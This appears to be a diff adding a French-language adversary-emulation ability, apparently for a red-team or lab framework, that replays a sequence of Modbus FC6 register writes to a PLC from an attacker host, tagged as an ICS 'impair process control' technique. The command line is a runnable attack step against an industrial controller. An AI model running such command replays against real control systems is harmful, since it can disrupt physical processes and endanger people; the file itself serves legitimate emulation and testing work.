@@ -1,0 +1,13 @@
+- id: 45d77683-b6d8-4c41-b34c-02df1a61312e
+  name: "C3 — rejeu de commande Modbus"
+  description: "Re-émission d'une séquence d'écritures FC6 vers PLC-1 depuis atk (modbus.py). ATT&CK ICS T1692.001."
+  tactic: impair-process-control
+  technique:
+    attack_id: T1692.001
+    name: "Replayed command message"
+  platforms:
+    linux:
+      sh:
+        command: |
+          python3 /atk/modbus.py rejouer plc1 --registre 1024 --valeurs 820,900,820,900,820 --periode 3
+        timeout: 120
